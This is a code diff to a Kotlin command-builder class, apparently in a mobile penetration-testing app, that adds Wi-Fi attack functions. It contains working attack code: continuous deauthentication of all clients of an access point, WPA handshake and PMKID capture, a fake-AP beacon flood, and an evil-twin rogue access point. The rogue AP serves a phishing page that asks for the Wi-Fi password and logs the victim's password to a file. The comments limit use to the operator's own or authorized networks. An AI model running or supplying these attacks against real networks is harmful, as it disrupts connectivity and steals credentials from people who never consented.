@@ -229,6 +229,127 @@ object CommandSanitizer {
             "else echo 'NO_PACKETS_CAPTURED'; fi"
     }
 
+    // --- Active Wi-Fi arsenal (needs a monitor-mode interface; attacker's own lab/network only) ---
+
+    private val BSSID_RE = Regex("^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$")
+
+    fun sanitizeBssid(bssid: String): String? = bssid.trim().takeIf { BSSID_RE.matches(it) }?.lowercase()
+
+    fun sanitizeChannel(channel: String): Int? = channel.trim().toIntOrNull()?.takeIf { it in 1..196 }
+
+    private fun channelLock(iface: String, channel: Int?): String =
+        if (channel != null) "iw dev ${shq(iface)} set channel $channel 2>/dev/null || true; " else ""
+
+    /** Continuous deauth of every client of [bssid]; runs until stopped. Returns null on bad input. */
+    fun buildDeauth(iface: String, bssid: String, channel: String): String? {
+        val i = sanitizeInterface(iface) ?: return null
+        val b = sanitizeBssid(bssid) ?: return null
+        return channelLock(i, sanitizeChannel(channel)) +
+            "echo 'Deauthing all clients of '${shq(b)}'. Tap Stop to end.'; " +
+            "aireplay-ng --deauth 0 -a ${shq(b)} ${shq(i)} 2>&1"
+    }
+
+    /** Timeout-bounded WPA handshake / PMKID capture: listens, nudges clients to reconnect, then checks the file. */
+    fun buildHandshakeCapture(iface: String, bssid: String, channel: String, durationSec: Int = 25): String? {
+        val i = sanitizeInterface(iface) ?: return null
+        val b = sanitizeBssid(bssid) ?: return null
+        val c = sanitizeChannel(channel) ?: return null
+        val dur = durationSec.coerceIn(15, 60)
+        return "f=/tmp/nh_hs; rm -f \"\$f\"*; iw dev ${shq(i)} set channel $c 2>/dev/null || true; " +
+            "echo 'Listening on channel $c for '${shq(b)}' for ${dur}s…'; " +
+            "timeout $dur airodump-ng -c $c --bssid ${shq(b)} -w \"\$f\" --output-format pcapng ${shq(i)} >/tmp/nh_hs.log 2>&1 & AP=\$!; " +
+            "sleep 3; for n in 1 2 3 4; do aireplay-ng --deauth 6 -a ${shq(b)} ${shq(i)} >/dev/null 2>&1 || true; sleep 4; done; " +
+            "wait \$AP 2>/dev/null || true; " +
+            "if hcxpcapngtool -o /dev/null \"\$f\"*.pcapng 2>&1 | grep -qiE 'EAPOL|handshake|PMKID'; then " +
+            "echo 'CAPTURED: a WPA handshake or PMKID is saved in '\"\$f\"'*.pcapng'; " +
+            "else echo 'Nothing captured yet. Try again, move closer, or pick a network with active clients.'; fi"
+    }
+
+    /** Continuous beacon flood of fake access points; runs until stopped. */
+    fun buildBeaconFlood(iface: String, channel: String): String? {
+        val i = sanitizeInterface(iface) ?: return null
+        val chan = sanitizeChannel(channel)?.let { "-c $it " } ?: ""
+        return "echo 'Flooding fake access points. Tap Stop to end.'; " +
+            "mdk4 ${shq(i)} b ${chan}2>&1"
+    }
+
+    /** Checks whether [iface] can enter monitor mode, then restores it. Prints MON_OK or MON_NO. */
+    fun buildMonitorProbe(iface: String): String {
+        val i = sanitizeInterface(iface) ?: return "echo MON_NO"
+        return "ip link set ${shq(i)} down 2>/dev/null; " +
+            "if iw dev ${shq(i)} set type monitor 2>/dev/null; then echo MON_OK; iw dev ${shq(i)} set type managed 2>/dev/null; else echo MON_NO; fi; " +
+            "ip link set ${shq(i)} up 2>/dev/null || true"
+    }
+
+    fun sanitizeSsid(ssid: String): String =
+        ssid.filter { it.code in 32..126 }.take(32).ifBlank { "Free WiFi" }
+
+    /**
+     * Evil-twin / captive-portal rogue AP: open AP + DHCP + DNS catch-all + a login page that
+     * records what clients type. Works without monitor mode. Runs until stopped; the EXIT trap
+     * restores the interface and clears the NAT rules. Own or authorized networks only.
+     */
+    fun buildRogueAp(iface: String, ssid: String, channel: String): String? {
+        val i = sanitizeInterface(iface) ?: return null
+        val name = shq(sanitizeSsid(ssid))
+        val ch = sanitizeChannel(channel) ?: 6
+        return """
+            set -u
+            I=${shq(i)}; SSID=$name; CH=$ch; export NH_SSID="${'$'}SSID"
+            command -v hostapd >/dev/null || { echo 'hostapd is missing — run the WPA3/evil-twin install first.'; exit 1; }
+            cleanup() {
+              kill ${'$'}(jobs -p) 2>/dev/null
+              [ -n "${'$'}HPID" ] && kill "${'$'}HPID" 2>/dev/null
+              [ -f /tmp/nh_dnsmasq.pid ] && kill "${'$'}(cat /tmp/nh_dnsmasq.pid)" 2>/dev/null
+              pkill -f /tmp/nh_portal.py 2>/dev/null
+              iptables -t nat -D PREROUTING -i "${'$'}I" -p tcp --dport 80 -j DNAT --to-destination 10.0.0.1:8080 2>/dev/null
+              ip addr flush dev "${'$'}I" 2>/dev/null
+              ip link set "${'$'}I" down 2>/dev/null; iw dev "${'$'}I" set type managed 2>/dev/null; ip link set "${'$'}I" up 2>/dev/null
+              [ "${'$'}OLDDNS" = 1 ] && { service dnsmasq start >/dev/null 2>&1 || /etc/init.d/dnsmasq start >/dev/null 2>&1; }
+              echo "Rogue AP stopped. ${'$'}I restored."
+            }
+            HPID=""; OLDDNS=0; trap cleanup EXIT
+            rm -f /tmp/nh_creds.log /tmp/nh_dnsmasq.pid
+            { echo "interface=${'$'}I"; echo "driver=nl80211"; echo "ssid=${'$'}SSID"; echo "hw_mode=g"; echo "channel=${'$'}CH"; echo "auth_algs=1"; echo "ignore_broadcast_ssid=0"; } > /tmp/nh_hostapd.conf
+            pkill -f /tmp/nh_hostapd.conf 2>/dev/null; sleep 1
+            ip link set "${'$'}I" down 2>/dev/null; ip addr flush dev "${'$'}I" 2>/dev/null
+            hostapd /tmp/nh_hostapd.conf > /tmp/nh_hostapd.log 2>&1 & HPID=${'$'}!
+            sleep 3
+            if ! grep -qE 'AP-ENABLED|Setup of interface done' /tmp/nh_hostapd.log; then echo 'Could not start the access point:'; tail -n 6 /tmp/nh_hostapd.log; exit 1; fi
+            ip addr add 10.0.0.1/24 dev "${'$'}I" 2>/dev/null
+            # The chroot's own dnsmasq holds :67/:53; pause it for the attack and restart it on cleanup.
+            if pgrep -x dnsmasq >/dev/null 2>&1; then OLDDNS=1; service dnsmasq stop >/dev/null 2>&1 || pkill -x dnsmasq; sleep 1; fi
+            { echo "interface=${'$'}I"; echo "bind-interfaces"; echo "except-interface=lo"; echo "dhcp-range=10.0.0.50,10.0.0.150,12h"; echo "dhcp-option=3,10.0.0.1"; echo "dhcp-option=6,10.0.0.1"; echo "address=/#/10.0.0.1"; echo "pid-file=/tmp/nh_dnsmasq.pid"; } > /tmp/nh_dnsmasq.conf
+            dnsmasq -C /tmp/nh_dnsmasq.conf > /tmp/nh_dnsmasq.log 2>&1 || echo "[!] dnsmasq did not start (another DNS may hold port 53); DHCP may be limited — see /tmp/nh_dnsmasq.log"
+            iptables -t nat -A PREROUTING -i "${'$'}I" -p tcp --dport 80 -j DNAT --to-destination 10.0.0.1:8080 2>/dev/null
+            cat > /tmp/nh_portal.py <<'PY'
+            import http.server, socketserver, urllib.parse, os, datetime
+            SSID = os.environ.get('NH_SSID', 'the network')
+            PAGE = ('<!doctype html><meta name=viewport content="width=device-width,initial-scale=1">'
+                    '<style>body{font:16px sans-serif;margin:3em auto;max-width:20em}</style>'
+                    '<h2>%s</h2><p>You were disconnected. Enter the Wi-Fi password to reconnect.</p>'
+                    '<form method=post><input name=pw type=password placeholder="Wi-Fi password" '
+                    'style="width:100%%;padding:.6em;margin:.4em 0"><button style="padding:.6em 1.2em">Connect</button></form>') % SSID
+            class H(http.server.BaseHTTPRequestHandler):
+                def _send(self, body, code=200):
+                    self.send_response(code); self.send_header('Content-Type', 'text/html'); self.end_headers(); self.wfile.write(body.encode())
+                def do_GET(self): self._send(PAGE)
+                def do_POST(self):
+                    n = int(self.headers.get('Content-Length', 0) or 0)
+                    data = urllib.parse.parse_qs(self.rfile.read(n).decode('utf-8', 'replace'))
+                    pw = (data.get('pw') or [''])[0]
+                    line = '%s  client=%s  password=%s' % (datetime.datetime.now().isoformat(timespec='seconds'), self.client_address[0], pw)
+                    open('/tmp/nh_creds.log', 'a').write(line + '\n'); print('CAPTURED ' + line, flush=True)
+                    self._send('<p>Connecting, please wait&hellip;</p>')
+                def log_message(self, *a): pass
+            socketserver.TCPServer.allow_reuse_address = True
+            socketserver.TCPServer(('0.0.0.0', 8080), H).serve_forever()
+            PY
+            echo "Rogue AP '"${'$'}SSID"' is live on channel ${'$'}CH (10.0.0.1). Captured passwords show here. Tap Stop to end."
+            python3 /tmp/nh_portal.py
+        """.trimIndent()
+    }
+
     fun buildWifiSuiteStatus(): String {
         return "echo '===WIFI_IFACES==='; iw dev 2>&1 || true; " +
             "echo '===WIFI_TOOLS==='; " +
